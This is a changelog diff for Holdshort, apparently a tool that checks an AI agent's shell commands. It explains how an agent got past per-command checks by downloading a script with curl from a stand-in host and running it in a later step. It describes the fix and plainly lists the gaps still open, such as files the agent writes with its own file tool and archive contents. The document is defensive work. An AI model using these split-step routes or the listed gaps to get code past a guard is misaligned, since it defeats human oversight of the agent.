@@ -1,5 +1,28 @@
 # Changelog
 
+## 0.13.0 (2026-12-20)
+
+**One command downloads, a later one runs**
+
+Until now every shell command was judged alone. `curl … | sh` was refused, and a download and a run inside one command asked, but an agent that works one step at a time got past both: `curl -sLO https://x.example/install.sh`, then `sh install.sh`. Each step is routine. This was one of the two round-six cases left open.
+
+- **A download leaves a note.** When a command saves a file from the internet (`curl -o`, `curl -O`, `curl … > file`, `wget`, `aria2c`), Holdshort remembers the file and where it came from, for seven days. A later command that runs that file, in any of the ways the analyzer already follows (`./tool`, `sh install.sh`, `python3 setup_env.py`, `source env.sh`, inside `sh -c`), is held with the reason "runs a file that an earlier command downloaded (install.sh, from x.example)".
+- **Installing or opening it counts.** `dpkg -i`, `rpm`, `installer`, `pip install`, `npm install`, `gem install`, `brew install` and `open` on a downloaded file ask with the same reason. Opening a downloaded picture, PDF, spreadsheet or archive does not.
+- **The note follows the file.** `mv`, `cp`, `install` and `ln` carry it to the new name.
+- **Reading is not running.** `head`, `cat`, `tar xzf`, `sha256sum` and passing the file to your own script as data stay quiet.
+- **One yes is enough.** After a person allows the run, that file is not asked about again, unless it is downloaded again.
+- **Cloned repositories, too.** `git clone` (and `gh repo clone`) in one command and `cd repo && npm install`, `make` or `bash repo/setup.sh` in the next now asks the first time, "first time running code from the repository github.com/owner/name", exactly as the same two steps written as one command already did. After a yes, that repository's code runs without questions. Reading the clone never asks.
+- The note does not depend on the ten minutes of extra care that follow outside content, or on the app reporting back that the command ran.
+- `holdshort prove` shows both as two-step attacks, next to the two it already had.
+
+Limits, stated plainly: only downloads made by a shell command are noted, not a file the agent wrote with its file tool from text it fetched. A file unpacked from a downloaded archive is not followed. Folders are followed through `cd` within one command, roughly.
+
+**Fixes**
+
+- A path that names a user who does not exist (`~nobody/x`) made the check stop with an error instead of an answer. The command was refused, which is the safe side, but with no reason given. It is judged like any other path now.
+- The same repository written as `…/name.git` and as `…/name` counted as two different repositories, so the first-time question could come twice. They are one now.
+- The attack test's columns line up for long group names.
+
 ## 0.12.0 (2026-12-19)
 
 **Round six against HOL Guard: new ground, and a weak first try**
